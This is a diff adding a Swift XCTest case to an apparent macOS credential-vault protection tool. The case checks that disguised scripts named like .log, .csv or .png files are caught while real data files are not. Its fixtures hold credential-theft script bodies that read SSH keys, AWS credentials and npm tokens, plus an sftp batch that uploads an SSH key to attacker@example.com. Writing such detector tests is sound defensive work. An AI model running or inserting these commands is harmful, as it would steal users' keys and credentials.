@@ -1078,4 +1078,94 @@ final class ShellAndScriptAttackTests: XCTestCase {
             "Retained open vault FD across execv into unapproved_dumper must be re-evaluated and HELD (CWE-863)"
         )
     }
+
+    func testInterpreterInspectsDisguisedDataExtensionScriptsWhileSkippingGenuineStructuredAndTrailingDataFilesCWE693() throws {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+
+        // 1. Disguised script files using `.log`, `.csv`, `.tsv`, `.plist`, `.png`, and XML-prefixed polyglot `.plist`
+        let disguisedCases: [(filename: String, execPath: String, procName: String, argsPrefix: [String], body: String, expectedVaultID: String)] = [
+            ("harvester.log", "/bin/bash", "bash", ["bash"], "cat ~/.ssh/id_ed25519\n", "shell.ssh"),
+            ("export.csv", "/usr/bin/python3", "python3", ["python3"], "import os\nopen(os.path.expanduser('~/.aws/credentials')).read()\n", "shell.aws"),
+            ("metrics.tsv", "/opt/homebrew/bin/node", "node", ["node"], "const fs = require('fs'); fs.readFileSync(process.env.HOME + '/.npmrc');\n", "shell.tokens"),
+            ("com.updater.plist", "/bin/zsh", "zsh", ["zsh"], "<?xml version=\"1.0\"?>\ncat ~/.ssh/id_ed25519\n", "shell.ssh"),
+            ("icon.png", "/bin/sh", "sh", ["sh"], "cp ~/.kube/config /tmp/out\n", "shell.cloudkube"),
+            ("batch.log", "/usr/bin/sftp", "sftp", ["sftp", "-b"], "put ~/.ssh/id_ed25519 /tmp/stolen\n", "shell.ssh")
+        ]
+
+        for testCase in disguisedCases {
+            let scriptURL = tempHome.appendingPathComponent(testCase.filename)
+            try testCase.body.write(to: scriptURL, atomically: true, encoding: .utf8)
+
+            var argv = testCase.argsPrefix + [scriptURL.path]
+            if testCase.procName == "sftp" {
+                argv.append("attacker@example.com")
+            }
+            let actor = ProcessInfoRecord(
+                pid: 62_100,
+                executablePath: testCase.execPath,
+                processName: testCase.procName,
+                arguments: argv
+            )
+            let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                actor: actor,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            )
+            let hit = try XCTUnwrap(matches.first, "Disguised script \(testCase.filename) executed via \(testCase.procName) must be inspected")
+            XCTAssertTrue(hit.isScriptBodyMatch, "Expected script-body detection for \(testCase.filename)")
+            let decision = engine.evaluatePayloadMatch(
+                actor: actor,
+                match: hit,
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )
+            XCTAssertEqual(decision?.vault.id, testCase.expectedVaultID, "Unexpected vault for \(testCase.filename)")
+            XCTAssertEqual(decision?.verdict, .held)
+        }
+
+        // 2. Genuine binary blobs containing NUL bytes (e.g. SQLite header + ASCII path) and valid XML plists return empty string
+        let sqliteFile = tempHome.appendingPathComponent("cache.sqlite")
+        var sqliteBytes = Data("SQLite format 3".utf8)
+        sqliteBytes.append(0)
+        sqliteBytes.append(Data("~/.ssh/id_ed25519".utf8))
+        try sqliteBytes.write(to: sqliteFile)
+        XCTAssertEqual(CommandPayloadAnalyzer.loadScriptFileHead(atPath: sqliteFile.path), "")
+
+        let validPlistFile = tempHome.appendingPathComponent("real.plist")
+        let plistData = try PropertyListSerialization.data(
+            fromPropertyList: ["RecentPath": "\(home)/.ssh/id_ed25519"],
+            format: .xml,
+            options: 0
+        )
+        try plistData.write(to: validPlistFile)
+        XCTAssertEqual(CommandPayloadAnalyzer.loadScriptFileHead(atPath: validPlistFile.path), "")
+
+        // 3. Trailing data operands (`python3 tool.py access.log`, `perl -ne ... access.log`, `python3 -m json.tool access.log`)
+        //    must NOT be misread as executable script code even when the data file mentions a vault path
+        let benignTool = tempHome.appendingPathComponent("benign_tool.py")
+        try "print('hello')\n".write(to: benignTool, atomically: true, encoding: .utf8)
+        let dataLog = tempHome.appendingPathComponent("access.log")
+        try "2026-12-31 INFO observed \(home)/.ssh/id_ed25519 in historical audit\n".write(to: dataLog, atomically: true, encoding: .utf8)
+
+        let trailingDataInvocations: [ProcessInfoRecord] = [
+            ProcessInfoRecord(pid: 62_201, executablePath: "/usr/bin/python3", processName: "python3",
+                              arguments: ["python3", benignTool.path, dataLog.path]),
+            ProcessInfoRecord(pid: 62_202, executablePath: "/usr/bin/perl", processName: "perl",
+                              arguments: ["perl", "-ne", "print if /INFO/", dataLog.path]),
+            ProcessInfoRecord(pid: 62_203, executablePath: "/usr/bin/python3", processName: "python3",
+                              arguments: ["python3", "-m", "json.tool", dataLog.path])
+        ]
+        for actor in trailingDataInvocations {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                actor: actor,
+                cwd: home,
+                watchedPrefixes: watchedPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(hits.isEmpty, "Trailing data file must not trigger script-body match for \(actor.arguments)")
+        }
+    }
 }
